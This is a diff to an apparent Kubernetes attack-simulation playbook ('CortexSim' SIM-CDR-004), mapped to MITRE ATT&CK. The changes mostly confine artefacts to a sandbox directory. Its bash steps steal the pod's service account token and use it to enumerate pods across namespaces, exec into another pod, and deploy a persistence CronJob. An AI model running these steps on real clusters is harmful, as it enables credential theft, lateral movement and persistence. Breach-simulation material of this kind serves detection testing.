@@ -59,11 +59,12 @@ echo '[*] Namespace enumeration complete'
 `id: step-02` · identity `container-runtime` · [`T1552.001`](https://attack.mitre.org/techniques/T1552/001/) · platforms `container` `k8s` · descends from `step-01` via `process_lineage`
 
 ```bash
+rm -rf /tmp/cortexsim-cdr-004 && mkdir -m 755 /tmp/cortexsim-cdr-004 || { echo "sandbox /tmp/cortexsim-cdr-004 could not be created fresh: something else is at that path" >&2; exit 1; }
 TOKEN_PATH="/var/run/secrets/kubernetes.io/serviceaccount/token" && \
 echo '[*] Extracting service account token...' && \
 cat "$TOKEN_PATH" 2>/dev/null | cut -c1-80 && echo '...[truncated]' && \
-cp "$TOKEN_PATH" /tmp/stolen_sa_token 2>/dev/null && \
-echo "[!] Token copied to /tmp/stolen_sa_token" && \
+cp "$TOKEN_PATH" /tmp/cortexsim-cdr-004/stolen_sa_token 2>/dev/null && \
+echo "[!] Token copied to /tmp/cortexsim-cdr-004/stolen_sa_token" && \
 ls -la /var/run/secrets/kubernetes.io/serviceaccount/ && \
 echo '[*] Service account credential harvest complete'
 ```
@@ -78,13 +79,14 @@ echo '[*] Service account credential harvest complete'
 `id: step-03` · identity `container-runtime` · [`T1613`](https://attack.mitre.org/techniques/T1613/) · platforms `container` `k8s` · descends from `step-02` via `shared_entity`
 
 ```bash
-which kubectl || (curl -LO "https://dl.k8s.io/release/$(curl -L -s https://dl.k8s.io/release/stable.txt)/bin/linux/amd64/kubectl" -o /tmp/kubectl 2>/dev/null && chmod +x /tmp/kubectl && alias kubectl=/tmp/kubectl); \
-KUBECTL=$(which kubectl 2>/dev/null || echo /tmp/kubectl) && \
-TOKEN=$(cat /tmp/stolen_sa_token 2>/dev/null) && \
+[ "$(stat -c %F:%u:%a /tmp/cortexsim-cdr-004 2>/dev/null)" = "directory:$(id -u):755" ] || { echo "sandbox /tmp/cortexsim-cdr-004 is missing or not ours: step-02 did not complete" >&2; exit 1; }
+which kubectl || (curl -LO "https://dl.k8s.io/release/$(curl -L -s https://dl.k8s.io/release/stable.txt)/bin/linux/amd64/kubectl" -o /tmp/cortexsim-cdr-004/kubectl 2>/dev/null && chmod +x /tmp/cortexsim-cdr-004/kubectl && alias kubectl=/tmp/cortexsim-cdr-004/kubectl); \
+KUBECTL=$(which kubectl 2>/dev/null || echo /tmp/cortexsim-cdr-004/kubectl) && \
+TOKEN=$(cat /tmp/cortexsim-cdr-004/stolen_sa_token 2>/dev/null) && \
 APISERVER="https://kubernetes.default.svc" && \
 echo '[*] Enumerating all pods across namespaces...' && \
 "$KUBECTL" --server="$APISERVER" --token="$TOKEN" --insecure-skip-tls-verify \
-  get pods --all-namespaces 2>&1 | tee /tmp/pod_enum.txt && \
+  get pods --all-namespaces 2>&1 | tee /tmp/cortexsim-cdr-004/pod_enum.txt && \
 echo '[*] Cross-namespace pod enumeration complete'
 ```
 
@@ -98,8 +100,9 @@ echo '[*] Cross-namespace pod enumeration complete'
 `id: step-04` · identity `node` · [`T1021.001`](https://attack.mitre.org/techniques/T1021/001/) · platforms `container` `k8s` · descends from `step-03` via `process_lineage`
 
 ```bash
-KUBECTL=$(which kubectl 2>/dev/null || echo /tmp/kubectl) && \
-TOKEN=$(cat /tmp/stolen_sa_token 2>/dev/null) && \
+s=$(stat -c %F:%u:%a /tmp/cortexsim-cdr-004 2>/dev/null); [ "$s" = "directory:0:755" ] || [ "$s" = "directory:$(id -u):755" ] || { echo "sandbox /tmp/cortexsim-cdr-004 is missing or not owned by root: step-02 did not complete" >&2; exit 1; }
+KUBECTL=$(which kubectl 2>/dev/null || echo /tmp/cortexsim-cdr-004/kubectl) && \
+TOKEN=$(cat /tmp/cortexsim-cdr-004/stolen_sa_token 2>/dev/null) && \
 APISERVER="https://kubernetes.default.svc" && \
 TARGET_POD=$("$KUBECTL" --server="$APISERVER" --token="$TOKEN" --insecure-skip-tls-verify \
   get pods --all-namespaces -o jsonpath='{.items[1].metadata.name}' 2>/dev/null) && \
@@ -121,10 +124,12 @@ echo '[!] Successfully executed command in adjacent pod' || echo '[-] Exec into 
 `id: step-05` · identity `container-runtime` · [`T1053.005`](https://attack.mitre.org/techniques/T1053/005/) · platforms `container` `k8s` · descends from `step-04` via `process_lineage`
 
 ```bash
-KUBECTL=$(which kubectl 2>/dev/null || echo /tmp/kubectl) && \
-TOKEN=$(cat /tmp/stolen_sa_token 2>/dev/null) && \
+[ "$(stat -c %F:%u:%a /tmp/cortexsim-cdr-004 2>/dev/null)" = "directory:$(id -u):755" ] || { echo "sandbox /tmp/cortexsim-cdr-004 is missing or not ours: step-02 did not complete" >&2; exit 1; }
+C=$(mktemp -d /tmp/cortexsim.XXXXXX) || exit 1; trap 'rm -rf "$C"' EXIT
+KUBECTL=$(which kubectl 2>/dev/null || echo /tmp/cortexsim-cdr-004/kubectl) && \
+TOKEN=$(cat /tmp/cortexsim-cdr-004/stolen_sa_token 2>/dev/null) && \
 APISERVER="https://kubernetes.default.svc" && \
-cat > /tmp/cortexsim-cronjob.yaml << 'CRONEOF'
+cat > "$C/cortexsim-cronjob.yaml" << 'CRONEOF'
 apiVersion: batch/v1
 kind: CronJob
 metadata:
@@ -145,7 +150,7 @@ spec:
           restartPolicy: OnFailure
 CRONEOF
 "$KUBECTL" --server="$APISERVER" --token="$TOKEN" --insecure-skip-tls-verify \
-  apply -f /tmp/cortexsim-cronjob.yaml 2>&1 && \
+  apply -f "$C/cortexsim-cronjob.yaml" 2>&1 && \
 echo '[!] Malicious CronJob deployed for persistence' || echo '[-] CronJob creation failed — may require additional RBAC'
 ```
 
@@ -164,7 +169,7 @@ echo '[!] Malicious CronJob deployed for persistence' || echo '[-] CronJob creat
 
 ```bash
 kubectl --insecure-skip-tls-verify delete cronjob cortexsim-persistence-sim -n default 2>/dev/null || true
-rm -f /tmp/stolen_sa_token /tmp/pod_enum.txt /tmp/cortexsim-cronjob.yaml /tmp/kubectl
+rm -rf /tmp/cortexsim-cdr-004
 echo '[CortexSim] SIM-CDR-004 cleanup complete'
 ```
 
